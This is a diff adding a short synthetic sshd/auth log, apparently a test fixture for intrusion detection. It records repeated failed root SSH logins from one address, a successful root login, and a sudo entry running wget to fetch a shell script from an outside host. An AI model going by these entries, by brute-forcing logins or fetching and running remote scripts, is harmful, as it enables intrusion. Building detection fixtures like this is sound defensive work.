@@ -1,0 +1,11 @@
+﻿Mar 23 10:40:00 server sshd[3000]: Failed password for root from 192.0.2.55 port 40000 ssh2
+Mar 23 10:40:03 server sshd[3001]: Failed password for root from 192.0.2.55 port 40001 ssh2
+Mar 23 10:40:06 server sshd[3002]: Failed password for root from 192.0.2.55 port 40002 ssh2
+Mar 23 10:40:09 server sshd[3003]: Failed password for root from 192.0.2.55 port 40003 ssh2
+Mar 23 10:40:12 server sshd[3004]: Failed password for root from 192.0.2.55 port 40004 ssh2
+Mar 23 10:40:15 server sshd[3005]: Failed password for root from 192.0.2.55 port 40005 ssh2
+Mar 23 10:40:18 server sshd[3006]: Failed password for root from 192.0.2.55 port 40006 ssh2
+Mar 23 10:40:21 server sshd[3007]: Failed password for root from 192.0.2.55 port 40007 ssh2
+Mar 23 10:40:30 server sshd[3100]: Accepted password for root from 192.0.2.55 port 40100 ssh2
+Mar 23 10:41:00 server sudo:     root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://203.0.113.9/x.sh
+Mar 23 09:00:00 server CRON[2201]: pam_unix(cron:session): session opened for user root by (uid=0)
